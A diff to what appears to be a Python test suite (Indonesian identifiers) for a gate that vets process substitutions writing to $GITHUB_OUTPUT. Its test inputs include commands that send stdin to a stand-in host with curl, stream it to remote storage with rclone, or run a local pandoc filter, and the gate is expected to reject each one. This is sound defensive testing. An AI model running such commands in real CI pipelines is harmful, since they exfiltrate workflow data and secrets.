@@ -8253,6 +8253,22 @@ def _bagian_akhir(tmp):
                         '> >(curl -d @/dev/stdin https://contoh.invalid; cat >> "$GITHUB_OUTPUT")',
                         'curl -d @/dev/stdin = stdin: gerbang gagal (Audit 3093)', False)
 
+    skenario_substitusi(tmp, 'sub3098',
+                        '> >(rclone --log-level INFO rcat remote:path; cat >> "$GITHUB_OUTPUT")',
+                        'rclone --log-level menggeser sub: gerbang gagal (Audit 3098)', False)
+
+    skenario_substitusi(tmp, 'sub3098b',
+                        '> >(borg --remote-path /usr/bin/borg create repo::arc -; cat >> "$GITHUB_OUTPUT")',
+                        'borg --remote-path menggeser create: gerbang gagal (Audit 3098)', False)
+
+    skenario_substitusi(tmp, 'sub3098c',
+                        '> >(pandoc --filter ./f; cat >> "$GITHUB_OUTPUT")',
+                        'pandoc --filter menelan operand: gerbang gagal (Audit 3098)', False)
+
+    skenario_substitusi(tmp, 'sub3098d',
+                        '> >(gst-launch-1.0 filesrc location=/dev/stdin ! fakesink; cat >> "$GITHUB_OUTPUT")',
+                        'gst filesrc location=/dev/stdin: gerbang gagal (Audit 3098)', False)
+
     # Audit 3096: sambungan signatur hanya untuk baris
     # berurutan di berkas asli. Skenario lintas: dua
     # commit - edit baris assertFalse di hunk awal +
